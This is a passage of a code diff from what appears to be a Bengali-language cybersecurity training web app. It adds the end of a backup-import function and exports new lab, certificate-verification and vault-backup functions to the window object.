+      });
+      const data = await res.json();
+      if (data.success && data.profile) {
+        applySignedInProfile(data.profile);
+        alert(`✅ ${data.profile.username} অ্যাকাউন্ট সফলভাবে ইম্পোর্ট ও রিস্টোর হয়েছে!`);
+        return;
+      }
+    } catch (e) {}
+
+    applySignedInProfile(flatAccount);
+    alert(`✅ ${flatAccount.username} লোকাল মোডে ইম্পোর্ট হয়েছে!`);
+  } catch (err) {
+    alert(err.message || 'ব্যাকআপ ফাইল ইম্পোর্ট ব্যর্থ হয়েছে।');
+  }
+}
+
 // Explicit Window Exports for 100% Reliable HTML onclick Binding
 if (typeof window !== 'undefined') {
   window.toggleAudio = toggleAudio;
@@ -3483,4 +4057,15 @@ if (typeof window !== 'undefined') {
   window.switchInstallTab = switchInstallTab;
   window.triggerDirectInstall = triggerDirectInstall;
   window.dismissTrainingInstallBanner = dismissTrainingInstallBanner;
+  window.answerDailyThreat = answerDailyThreat;
+  window.switchLabSimulator = switchLabSimulator;
+  window.startPhishingLab = startPhishingLab;
+  window.answerPhishingRound = answerPhishingRound;
+  window.startFirewallLab = startFirewallLab;
+  window.answerFirewallRound = answerFirewallRound;
+  window.verifyCertificateByCode = verifyCertificateByCode;
+  window.handleVerifyCertificateSubmit = handleVerifyCertificateSubmit;
+  window.closeVerifyCertModal = closeVerifyCertModal;
+  window.downloadVaultBackup = downloadVaultBackup;
+  window.handleImportVaultFile = handleImportVaultFile;
 }
